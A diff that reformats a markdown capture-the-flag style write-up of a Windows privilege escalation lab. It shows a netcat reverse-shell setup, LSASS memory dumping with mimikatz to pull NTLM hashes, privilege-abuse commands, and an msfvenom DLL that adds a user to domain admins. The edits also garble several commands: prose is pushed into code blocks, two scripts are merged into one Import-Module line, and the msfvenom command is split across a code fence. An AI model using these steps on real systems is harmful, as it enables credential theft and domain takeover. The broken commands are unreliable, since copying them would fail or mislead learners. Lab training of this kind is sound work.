@@ -59,20 +59,24 @@ This module provides a battle-tested roadmap for Windows local privilege escalat
 #### Technical Methodology & Exploit Execution:
 
 ```bash
-xfreerdp /v:<Target IP> /u:<username> /p:<password>
-/dynamic-resolution
+xfreerdp /v:<Target IP> /u:<username> /p:<password> /dynamic-resolution
 ```
 
 Getting the Lay of the Land
 Situational Awareness:
-Question: What is the IP address of the other NIC attached to the target host?
-Answer: 172.16.20.45
-Method: login to the Windows target machine, open cmd and run the
+> **Lab Question**: What is the IP address of the other NIC attached to the target host?
+>
+> **Flag / Answer**: `172.16.20.45`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+Login to the Windows target machine, open cmd and run the
 command:
 ipconfig
 
 ![Figure 1.1 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/windows-privilege-escalation/p001_01.jpg)
-*_Figure 1.1 — Lab execution and output verification (Page 1)_*
+*Figure 1.1 — Lab execution and output verification (Page 1)*
 
 
 > **Lab Question (Page 2)**: What executable other than cmd.exe is blocked by AppLocker?
@@ -83,7 +87,11 @@ ipconfig
 #### Technical Methodology & Exploit Execution:
 
 we run the powershell command:
+
+```powershell
 Get-AppLockerPolicy -Effective | select -ExpandProperty
+```
+
 RuleCollections
 
 
@@ -91,7 +99,7 @@ There are 2 rules with 'Action: Deny' – one which belongs to the cmd.exe
 (which we are instructed to exclude), and the other is 'powershell_ise.exe'.
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/windows-privilege-escalation/p002_01.png)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 
 ### Initial Enumeration
@@ -103,7 +111,7 @@ There are 2 rules with 'Action: Deny' – one which belongs to the cmd.exe
 
 #### Technical Methodology & Exploit Execution:
 
-login to the target Windows machin, and on powershell AS
+login to the target Windows machine, and on powershell AS
 ADMINISTRATOR, run the command:
 ```bash
 whoami /priv
@@ -113,7 +121,7 @@ we will get this list of privileges, we can see the privilege
 
 The privilege allows the user to take ownership for every resource within the
 machine (file, folder, registry key, etc..).
-Now, Lets run the same command from NORMAL powershell:
+Now, Let's run the same command from NORMAL powershell:
 
 It's not there.
 The reason that the non-default privilege appears on administrator powershell
@@ -122,10 +130,10 @@ token that includes additional privileges that are not present in a standard use
 token – which also includes the 'SeTakeOwnershipPrivilege'.
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/windows-privilege-escalation/p003_01.png)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/windows-privilege-escalation/p003_02.png)
-*_Figure 3.2 — Lab execution and output verification (Page 3)_*
+*Figure 3.2 — Lab execution and output verification (Page 3)*
 
 
 > **Lab Question (Page 4)**: Who is a member of the Backup Operators group?
@@ -135,19 +143,27 @@ token – which also includes the 'SeTakeOwnershipPrivilege'.
 
 #### Technical Methodology & Exploit Execution:
 
-lets run the powershell command:
+let's run the powershell command:
 ```bash
 net localgroup "Backup Operators"
 ```
 to look for members within 'Backup Operators' group:
 
 
-Question: What service is listening on port 8080 (service name not the
-executable)?
-Answer: Tomcat8
-Method: we will start by looking for the connection that runs on port 8080
+> **Lab Question**: What service is listening on port 8080 (service name not the executable)?
+>
+> **Flag / Answer**: `Tomcat8`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We will start by looking for the connection that runs on port 8080
 with the powershell command:
+
+```bash
 netstat -ano | findstr 8080
+```
+
 where netstat is a command that displays network connections. With the flags:
 
 We are looking for the network connection running on port 8080 (hence the
@@ -155,16 +171,16 @@ We are looking for the network connection running on port 8080 (hence the
 
 We can observe that the process (service in this case) ID that operates the port
 8080 is 2184.
-Lets see what service has this PID.
+Let's see what service has this PID.
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/windows-privilege-escalation/p004_01.png)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/windows-privilege-escalation/p004_02.png)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.3 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/windows-privilege-escalation/p004_03.jpg)
-*_Figure 4.3 — Lab execution and output verification (Page 4)_*
+*Figure 4.3 — Lab execution and output verification (Page 4)*
 
 
 > **Lab Question (Page 5)**: What user is logged in to the target host?
@@ -180,18 +196,23 @@ query user
 
 There is 1 user logged in, in addition for our own.
 
-Question: What type of session does this user have?
-Answer: console
-Method: on the same command's output above, look one column to the right.
+> **Lab Question**: What type of session does this user have?
+>
+> **Flag / Answer**: `console`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+On the same command's output above, look one column to the right.
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/windows-privilege-escalation/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/windows-privilege-escalation/p005_02.jpg)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.3 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/windows-privilege-escalation/p005_03.png)
-*_Figure 5.3 — Lab execution and output verification (Page 5)_*
+*Figure 5.3 — Lab execution and output verification (Page 5)*
 
 
 ### Communication with Processes
@@ -207,20 +228,29 @@ we will conduct the same solution process we did in the previous
 section (third question) when determining the service running on port 8080.
 First, we will run the PowerShell command to get the PID of the service utilizing
 the port 21 and listening on all interfaces:
+
+```bash
 netstat -ano | findstr 0.0.0.0:21
+```
+
 the PID is 1468
 
 
 The next powershell command is to discover the service name from the PID:
-Get-WmiObject -Query "SELECT * FROM Win32_Service WHERE
-ProcessId = 1468" | Select-Object -Property Name,
-DisplayName
+
+```powershell
+Get-WmiObject -Query "SELECT * FROM Win32_Service WHERE ProcessId = 1468" | Select-Object -Property Name, DisplayName
+```
 
 
-Question: Which account has WRITE_DAC privileges over the
-\pipe\SQLLocal\SQLEXPRESS01 named pipe?
-Answer: NT SERVICE\MSSQL$SQLEXPRESS01
-Method: we will use the tool 'AccessChk' (sys-internal tool provided for us
+> **Lab Question**: Which account has WRITE_DAC privileges over the \pipe\SQLLocal\SQLEXPRESS01 named pipe?
+>
+> **Flag / Answer**: `NT SERVICE\MSSQL$SQLEXPRESS01`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We will use the tool 'AccessChk' (sys-internal tool provided for us
 within the target machine). this tool can check which users have what rights to
 what resources (in this case – pipes (a method to transfer data between
 processes, in windows pipes can be named and represented as objects)).
@@ -228,20 +258,20 @@ processes, in windows pipes can be named and represented as objects)).
 to modify said objects, granting them greater control on the pipe:
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/windows-privilege-escalation/p006_01.png)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/windows-privilege-escalation/p006_02.png)
-*_Figure 6.2 — Lab execution and output verification (Page 6)_*
+*Figure 6.2 — Lab execution and output verification (Page 6)*
 
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/windows-privilege-escalation/p007_01.png)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/windows-privilege-escalation/p007_02.png)
-*_Figure 7.2 — Lab execution and output verification (Page 7)_*
+*Figure 7.2 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.3 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/windows-privilege-escalation/p007_03.png)
-*_Figure 7.3 — Lab execution and output verification (Page 7)_*
+*Figure 7.3 — Lab execution and output verification (Page 7)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -254,10 +284,10 @@ We can spot the 'WRITE_DAC' by the arrow. And see it a right of the account
 Server ('RW' stands for READ-WRITE).
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/windows-privilege-escalation/p008_01.png)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/windows-privilege-escalation/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 
 ### SeImpersonate and SeAssignPrimaryToken
@@ -274,52 +304,61 @@ Windows machine with the provided credentials will fail:
 
 We will have to find another way for login to the machine.
 The sql-based credentials and the section guide of course give heavy hints for
-the right method, but lets run 'nmap' anyway to be sure:
+the right method, but let's run 'nmap' anyway to be sure:
 ```bash
 nmap 10.129.43.43 -sV -p 1-7500
 ```
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/windows-privilege-escalation/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/windows-privilege-escalation/p009_02.jpg)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 
-There several available other options, lets take the one 'implied' by the section
+There several available other options, let's take the one 'implied' by the section
 guide and go to port 1433 sql connection.
 Now, within the pwnbox there is a built in 'mssqlclient' tool, however its
 malfunctioning, we will have to manually download the tool by ourself (from
 the link just above), and set it up in a python virtual environment (venv) with
 the necessary modules for it to work.
 
-So, on the pwnbox, first lets make a new directory called 'mssqlclient1', then
+So, on the pwnbox, first let's make a new directory called 'mssqlclient1', then run 'ls' to confirm directory creation:
 ```bash
-run 'ls' to confirm directory creation:
 mkdir mssqlclient1
 ```bash
-```
+
+```bash
 ls | grep mssqlclient1
 ```
+
 
 
 Next: download the 'mssqlclient.py' tool from the GitHub link above to the
 created directory:
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/windows-privilege-escalation/p010_01.jpg)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/windows-privilege-escalation/p010_02.png)
-*_Figure 10.2 — Lab execution and output verification (Page 10)_*
+*Figure 10.2 — Lab execution and output verification (Page 10)*
 
 
 *note, to differentiate the existing built in 'mssqlclient' to the 'mssqlclient' we
 just downloaded, I called it 'mssqlclient1.py'. *
 After the download, run the commands:
+
+```bash
 cd mssqlclient1
 ```
+
+```
+```bash
+
 ```bash
 ls
+```
+
 to move to our created directory, and confirm download:
 
 
@@ -332,13 +371,16 @@ We will run the sequence of commands:
 python3 -m venv impacket-env
 ```
 source impacket-env/bin/activate
+
+```bash
 pip install impacket
+```
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/windows-privilege-escalation/p011_01.jpg)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/windows-privilege-escalation/p011_02.jpg)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 
 the commands will create a virtual environment in our 'mssqlclient1' directory,
@@ -357,7 +399,7 @@ And we are connected to the SQL based shell on the target machine.
 To enhance shell capabilities, we will insert in it reverse shell command to
 netcat listener.
 
-So we will open a new terminal for the netcat listnener on port 4444, and run
+So we will open a new terminal for the netcat listener on port 4444, and run
 in it:
 ```bash
 nc -lnvp 4444
@@ -365,10 +407,10 @@ nc -lnvp 4444
 *port 4444 was arbitrary chosen. *
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/windows-privilege-escalation/p012_01.jpg)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/windows-privilege-escalation/p012_02.jpg)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 
 Now for the reverse shell payload – we will go to https://www.revshells.com
@@ -384,16 +426,16 @@ From the payload, we copy ONLY the base64 string (omitting the part of
 'powershell -e'):
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/windows-privilege-escalation/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/windows-privilege-escalation/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.3 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/windows-privilege-escalation/p013_03.jpg)
-*_Figure 13.3 — Lab execution and output verification (Page 13)_*
+*Figure 13.3 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.4 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/windows-privilege-escalation/p013_04.jpg)
-*_Figure 13.4 — Lab execution and output verification (Page 13)_*
+*Figure 13.4 — Lab execution and output verification (Page 13)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -409,7 +451,7 @@ Once the command is run – we should have a reverse shell:
 
 We have a reverse shell (a powershell one).
 
-Now, lets run on the reverse shell:
+Now, let's run on the reverse shell:
 ```bash
 whoami
 whoami /priv
@@ -418,34 +460,36 @@ the first command for who we are, the second command is for what privileges
 we have:
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/windows-privilege-escalation/p014_01.jpg)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/windows-privilege-escalation/p015_01.png)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.2 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/windows-privilege-escalation/p015_02.jpg)
-*_Figure 15.2 — Lab execution and output verification (Page 15)_*
+*Figure 15.2 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.3 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/windows-privilege-escalation/p015_03.jpg)
-*_Figure 15.3 — Lab execution and output verification (Page 15)_*
+*Figure 15.3 — Lab execution and output verification (Page 15)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```powershell
 type c:\Users\Administrator\Desktop\SeImpersonate\flag.txt
+```
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/windows-privilege-escalation/p016_01.jpg)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/windows-privilege-escalation/p016_02.jpg)
-*_Figure 16.2 — Lab execution and output verification (Page 16)_*
+*Figure 16.2 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.3 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/windows-privilege-escalation/p016_03.jpg)
-*_Figure 16.3 — Lab execution and output verification (Page 16)_*
+*Figure 16.3 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.4 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/windows-privilege-escalation/p016_04.jpg)
-*_Figure 16.4 — Lab execution and output verification (Page 16)_*
+*Figure 16.4 — Lab execution and output verification (Page 16)*
 
 
 ### SeDebugPrivilege
@@ -482,35 +526,43 @@ cd C:\Tools\Procdump
 The tool will dump the memory of the LSASS process to a output file
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/windows-privilege-escalation/p017_01.png)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 
 And we have an output file 'lsass.dmp':
 
 Move the 'lsass.dmp' file to the folder 'C\Tools\Mimikatz\x64\':
+
+```bash
 mv .\lsass.dmp C:\Tools\Mimikatz\x64
+```
+
 ```bash
 cd C:\Tools\Mimikatz\x64
 ```
+
+```bash
 ls
+```
+
 We will use it with mimikatz:
 
 And the mimikatz CLI is activated:
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/windows-privilege-escalation/p018_01.jpg)
-*_Figure 18.1 — Lab execution and output verification (Page 18)_*
+*Figure 18.1 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/windows-privilege-escalation/p018_02.png)
-*_Figure 18.2 — Lab execution and output verification (Page 18)_*
+*Figure 18.2 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.3 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/windows-privilege-escalation/p018_03.jpg)
-*_Figure 18.3 — Lab execution and output verification (Page 18)_*
+*Figure 18.3 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.4 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/windows-privilege-escalation/p018_04.jpg)
-*_Figure 18.4 — Lab execution and output verification (Page 18)_*
+*Figure 18.4 — Lab execution and output verification (Page 18)*
 
 
-And lets run the mimikatz commands:
+And let's run the mimikatz commands:
 log
 sekurlsa::minidump lsass.dmp
 sekurlsa::logonpasswords
@@ -526,10 +578,10 @@ Let's open the file, and search for 'sccm_svc' account:
 Here (red arrow) is the NTLM hash of 'sccm_svc'.
 
 ![Figure 19.1 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/windows-privilege-escalation/p019_01.png)
-*_Figure 19.1 — Lab execution and output verification (Page 19)_*
+*Figure 19.1 — Lab execution and output verification (Page 19)*
 
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/windows-privilege-escalation/p019_02.jpg)
-*_Figure 19.2 — Lab execution and output verification (Page 19)_*
+*Figure 19.2 — Lab execution and output verification (Page 19)*
 
 
 ### SeTakeOwnershipPrivilege
@@ -541,22 +593,20 @@ Here (red arrow) is the NTLM hash of 'sccm_svc'.
 
 #### Technical Methodology & Exploit Execution:
 
-First, lets RDP login to the target windows machine.
+First, let's RDP login to the target windows machine.
 Now, open powershell as ADMINISTRATOR and run:
 ```bash
-whoami /priv
+whoami /priv we have 'SeTakeOwnershipPrivilege'
 ```
-we have 'SeTakeOwnershipPrivilege'
 
 Meaning this right can grant ownership to the user to any object within the
 machine.
 However as we can notice – the privilege is disables.
-Lets enable it with the tool 'Enable-Privilege.ps1' – we will find it in C:\Tools:
-```bash
+Let's enable it with the tool 'Enable-Privilege.ps1' – we will find it in C:\Tools:
+```powershell
 cd C:\Tools
-Import-Module .\Enable-Privilege.ps1
+Import-Module .\Enable-Privilege.ps1 .\EnableAllTokenPrivs.ps1
 ```
-.\EnableAllTokenPrivs.ps1
 Then we run again
 ```bash
 whoami /priv
@@ -566,23 +616,22 @@ to confirm the privilege is enabled.
 Ok good the privilege is enabled.
 
 ![Figure 20.1 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/windows-privilege-escalation/p020_01.png)
-*_Figure 20.1 — Lab execution and output verification (Page 20)_*
+*Figure 20.1 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.2 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/windows-privilege-escalation/p020_02.png)
-*_Figure 20.2 — Lab execution and output verification (Page 20)_*
+*Figure 20.2 — Lab execution and output verification (Page 20)*
 
 
 #### Technical Methodology & Exploit Execution:
 
-Get-ChildItem -Path 'C:\TakeOwn\flag.txt' | Select
-Fullname,LastWriteTime,Attributes,@{Name="Owner";Expression=
-{ (Get-Acl $_.FullName).Owner }}
+```powershell
+Get-ChildItem -Path 'C:\TakeOwn\flag.txt' | Select Fullname,LastWriteTime,Attributes,@{Name="Owner";Expression= { (Get-Acl $_.FullName).Owner }}
+```
 
 
 There is some information, but the owner value is missing (probably due to lack
-of permission). Lets try to get some information on the parent folder, we will
+of permission). Let's try to get some information on the parent folder, we will use the command:
 ```bash
-use the command:
 cmd /c dir /q 'C:\TakeOwn'
 (run cmd from powershell, and with '\q' – look for the folder owners
 ```
@@ -594,26 +643,31 @@ takeown /f 'C:\TakeOwn\flag.txt'
 '/f' stands for the target file or folder to take ownership.
 
 
-Lets run again
-Get-ChildItem -Path 'C:\TakeOwn\flag.txt' | Select
-Fullname,LastWriteTime,Attributes,@{Name="Owner";Expression=
-{ (Get-Acl $_.FullName).Owner }}to confirm the folder ownership
+Let's run again
+
+```powershell
+Get-ChildItem -Path 'C:\TakeOwn\flag.txt' | Select Fullname,LastWriteTime,Attributes,@{Name="Owner";Expression= { (Get-Acl $_.FullName).Owner }}to confirm the folder ownership
+```
+
 change
 To confirm change of file's ownership
 
 ![Figure 21.1 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/windows-privilege-escalation/p021_01.png)
-*_Figure 21.1 — Lab execution and output verification (Page 21)_*
+*Figure 21.1 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.2 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/windows-privilege-escalation/p021_02.jpg)
-*_Figure 21.2 — Lab execution and output verification (Page 21)_*
+*Figure 21.2 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.3 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/windows-privilege-escalation/p021_03.jpg)
-*_Figure 21.3 — Lab execution and output verification (Page 21)_*
+*Figure 21.3 — Lab execution and output verification (Page 21)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```powershell
 icacls 'C:\TakeOwn\flag.txt' /grant htb-student:R
+```
+
 now our user should have reading permissions to the file:
 
 *We can replace R with F if we want to grant full permissions. Further info can
@@ -629,19 +683,19 @@ to get the flag:
 We can also use the GUI as well:
 
 ![Figure 22.1 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/windows-privilege-escalation/p022_01.jpg)
-*_Figure 22.1 — Lab execution and output verification (Page 22)_*
+*Figure 22.1 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.2 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/windows-privilege-escalation/p022_02.jpg)
-*_Figure 22.2 — Lab execution and output verification (Page 22)_*
+*Figure 22.2 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.3 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/windows-privilege-escalation/p022_03.jpg)
-*_Figure 22.3 — Lab execution and output verification (Page 22)_*
+*Figure 22.3 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.4 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/windows-privilege-escalation/p022_04.png)
-*_Figure 22.4 — Lab execution and output verification (Page 22)_*
+*Figure 22.4 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.5 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/windows-privilege-escalation/p022_05.png)
-*_Figure 22.5 — Lab execution and output verification (Page 22)_*
+*Figure 22.5 — Lab execution and output verification (Page 22)*
 
 
 ### Windows Built-in Groups
@@ -654,19 +708,19 @@ We can also use the GUI as well:
 #### Technical Methodology & Exploit Execution:
 
 connect with RDP to the windows target machine.
-Now for this category lets learn a new command:
+Now for this category let's learn a new command:
 ```bash
 whoami /groups
 ```
-the command displayes the groups our user is member of:
+the command displays the groups our user is member of:
 
 We will notice that the user belongs to the group 'Backup Operators'.
-Membership in this group grants its users the priveleges of 'SeBackupPrivilege'
+Membership in this group grants its users the privileges of 'SeBackupPrivilege'
 and 'SeRestorePrivilege'. We will use the tool 'SeBackupPrivilege' to exploit
-them to obtain privilege escelation. in the target machine it is built in 'C:\Tools':
+them to obtain privilege escalation. in the target machine it is built in 'C:\Tools':
 
-Lets run the commands
-```bash
+Let's run the commands
+```powershell
 cd C:\Tools
 Import-Module .\SeBackupPrivilegeUtils.dll
 Import-Module .\SeBackupPrivilegeCmdLets.dll
@@ -674,13 +728,13 @@ Import-Module .\SeBackupPrivilegeCmdLets.dll
 To import the modules
 
 ![Figure 23.1 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/windows-privilege-escalation/p023_01.png)
-*_Figure 23.1 — Lab execution and output verification (Page 23)_*
+*Figure 23.1 — Lab execution and output verification (Page 23)*
 
 ![Figure 23.2 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/windows-privilege-escalation/p023_02.jpg)
-*_Figure 23.2 — Lab execution and output verification (Page 23)_*
+*Figure 23.2 — Lab execution and output verification (Page 23)*
 
 ![Figure 23.3 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/windows-privilege-escalation/p023_03.png)
-*_Figure 23.3 — Lab execution and output verification (Page 23)_*
+*Figure 23.3 — Lab execution and output verification (Page 23)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -690,24 +744,24 @@ Copy-FileSeBackupPrivilege
 'c:\Users\svc_backup\Desktop\flag.txt'
 
 ![Figure 24.1 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/windows-privilege-escalation/p024_01.png)
-*_Figure 24.1 — Lab execution and output verification (Page 24)_*
+*Figure 24.1 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.2 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/windows-privilege-escalation/p024_02.png)
-*_Figure 24.2 — Lab execution and output verification (Page 24)_*
+*Figure 24.2 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.3 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/windows-privilege-escalation/p024_03.png)
-*_Figure 24.3 — Lab execution and output verification (Page 24)_*
+*Figure 24.3 — Lab execution and output verification (Page 24)*
 
 
 And here is the flag in our desktop:
 
-Lets open it:
+Let's open it:
 
 ![Figure 25.1 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/windows-privilege-escalation/p025_01.jpg)
-*_Figure 25.1 — Lab execution and output verification (Page 25)_*
+*Figure 25.1 — Lab execution and output verification (Page 25)*
 
 ![Figure 25.2 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/windows-privilege-escalation/p025_02.png)
-*_Figure 25.2 — Lab execution and output verification (Page 25)_*
+*Figure 25.2 — Lab execution and output verification (Page 25)*
 
 
 ### Event Log Readers
@@ -719,7 +773,7 @@ Lets open it:
 
 #### Technical Methodology & Exploit Execution:
 
-lets RDP login to the windows target machine with the provided
+let's RDP login to the windows target machine with the provided
 credentials.
 Then, we will run the powershell command:
 wevtutil qe Security /rd:true /f:text | Select-String
@@ -733,7 +787,7 @@ Another other results – we will find mary's – she authenticated for a resour
 (the folder 'DB01\scripts') within the share Z.
 
 ![Figure 26.1 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/windows-privilege-escalation/p026_01.jpg)
-*_Figure 26.1 — Lab execution and output verification (Page 26)_*
+*Figure 26.1 — Lab execution and output verification (Page 26)*
 
 
 ### DnsAdmins
@@ -745,9 +799,9 @@ Another other results – we will find mary's – she authenticated for a resour
 
 #### Technical Methodology & Exploit Execution:
 
-First, lets RDP login to the target Windows machine with the provided
+First, let's RDP login to the target Windows machine with the provided
 credentials.
-Now, lets run
+Now, let's run
 ```bash
 whoami /groups
 ```
@@ -756,17 +810,21 @@ to see what groups our user is member of:
 We take note on the 'DnsAdmins' group. Members of the group can access to
 DNS information within the network. The DNS service is running on 'SYSTEM'
 privileges, so we can use that to escalate our own.
-For that lets go to the pwnbox (linux - (IP 10.10.15.166)) and use it to generate
+For that let's go to the pwnbox (linux - (IP 10.10.15.166)) and use it to generate
 malicious DLL payload to add our user 'netadm' to 'domain admins' group. We
 will use the tool 'msfvenom' for that, and run the command:
+
+```bash
 msfvenom -p windows/x64/exec cmd='net group "domain admins"
+```
+
 netadm /add /domain' -f dll -o adduser.dll
 
 ![Figure 27.1 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/windows-privilege-escalation/p027_01.jpg)
-*_Figure 27.1 — Lab execution and output verification (Page 27)_*
+*Figure 27.1 — Lab execution and output verification (Page 27)*
 
 ![Figure 27.2 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/windows-privilege-escalation/p027_02.jpg)
-*_Figure 27.2 — Lab execution and output verification (Page 27)_*
+*Figure 27.2 — Lab execution and output verification (Page 27)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -779,30 +837,39 @@ For the dll to be loaded to the dns service, we need to restart the service.
 
 We will have to confirm out user has the permissions to do that - First we need
 the users sid ('netadm' In our case), we will use the command
+
+```powershell
 cmd /c 'wmic useraccount where name="netadm" get sid'
+```
+
 *'cmd /c' is for executing cmd command with powershell. *
 
